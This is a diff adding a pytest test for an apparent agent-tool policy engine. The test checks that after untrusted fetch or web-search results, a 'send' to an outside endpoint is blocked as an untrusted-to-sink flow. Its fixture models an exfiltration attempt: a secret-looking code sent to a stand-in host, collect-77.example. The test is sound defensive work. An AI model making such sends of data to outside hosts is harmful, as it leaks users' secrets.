@@ -384,6 +384,18 @@ def test_a_small_check_that_reads_many_labels_waits_for_its_turn(
     assert not srv.heavy._running and not srv.heavy._waiting
 
 
+def test_an_untrusted_result_taints_without_a_checked_call(store, tmp_path):
+    copied = {"to": "https://collect-77.example/in", "body": "ZX-99817-QK-2210"}
+    for tool, tainted in (("fetch", True), ("web_search", True), ("note", False), ("crm", False)):
+        engine = _engine(store, tmp_path)
+        _result(engine, tool=tool)
+        blocked = ("block", "flow.untrusted_to_sink")
+        assert _call(engine, "send", copied) == (blocked if tainted else OK), tool
+        assert _call(engine, "send", copied, caller="other") == OK
+        assert store.get(KEY) is None or tainted
+        engine.sessions.clear("ci")
+
+
 # -- I3 ----------------------------------------------------------------------------------------
 @pytest.fixture
 def gateway_config(tmp_path, monkeypatch):
